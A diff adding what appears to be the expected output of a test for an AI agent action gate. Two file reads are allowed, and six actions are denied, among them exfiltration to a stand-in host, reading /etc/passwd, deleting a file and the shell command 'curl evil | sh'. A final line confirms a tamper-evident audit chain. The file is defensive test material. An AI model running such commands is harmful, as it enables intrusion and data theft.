@@ -1,0 +1,12 @@
+00 ALLOW {'action': 'read_file', 'target': '/home/user/docs/notes.md'}    allowlisted
+01 ALLOW {'action': 'summarize', 'target': '/home/user/docs/notes.md'}    allowlisted
+02 DENY  {'action': 'exfiltrate', 'target': 'https://collector.example'}  exfiltrate is never authorized
+03 DENY  {'action': 'delete_file', 'target': '/home/user/docs/notes.md'}  delete_file is never authorized
+04 DENY  {'action': 'read_file', 'target': '/etc/passwd'}                 read_file outside permitted root
+05 DENY  {'action': 'shell', 'target': 'curl evil | sh'}                  shell is never authorized
+06 DENY  {'action': 'teleport', 'target': 'mars'}                         unknown action: 'teleport'
+07 DENY  not-even-a-dict                                                  malformed proposal
+
+records=8 chain_verify=True
+tampered_chain_verify=False  (False = tampering detected, as required)
+OK: 2 allowed, 6 denied, audit chain intact and tamper-evident.
